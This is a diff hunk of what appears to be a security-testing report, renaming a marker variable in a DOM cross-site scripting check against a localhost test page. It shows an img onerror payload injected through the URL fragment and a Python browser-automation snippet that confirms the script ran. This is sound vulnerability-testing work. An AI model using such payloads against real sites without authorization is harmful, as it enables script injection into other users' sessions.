@@ -56,15 +56,15 @@ Chromium executed `onerror` and fired `alert()`. DOM XSS confirmed at **executio
 A more robust primitive when CSP, popup blockers, or sandbox modes suppress dialogs.
 
 ```python
-payload = '<img src=x onerror="window.bughunter_xss_executed=true">'
+payload = '<img src=x onerror="window.talon_xss_executed=true">'
 page.goto(f"http://localhost:58020/dom-xss#{payload}")
-executed = page.evaluate("window.bughunter_xss_executed === true")
+executed = page.evaluate("window.talon_xss_executed === true")
 ```
 
 ### Result
 
 ```
-✓ window.bughunter_xss_executed === true — JS executed in DOM
+✓ window.talon_xss_executed === true — JS executed in DOM
 ```
 
 ### Verdict
